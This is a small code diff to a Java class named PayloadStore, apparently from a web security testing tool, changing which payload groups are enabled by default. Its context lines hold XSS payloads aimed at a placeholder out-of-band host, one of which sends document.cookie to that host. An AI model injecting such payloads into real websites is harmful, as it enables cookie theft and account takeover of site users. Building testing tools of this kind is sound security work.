@@ -259,10 +259,8 @@ public final class PayloadStore {
                 "<img src=//OOBHOST>", "\"><img src=x onerror=this.src='//OOBHOST/'+document.cookie>",
                 "javascript:fetch('//OOBHOST')"));
 
-        s.groups.keySet().forEach(name -> s.enabled.put(name, false));
-        s.enabled.put("Special chars", true);
-        s.enabled.put("SQL Injection", true);
-        s.oobNames.forEach(n -> s.enabled.put(n, true));   // OOB presets on by default (only fire when OOB toggle is on)
+        // All presets (normal + OOB) enabled by default; addGroup/addOobGroup already set them on.
+        // OOB presets only actually fire when the OOB toggle is on in Settings.
         return s;
     }
 
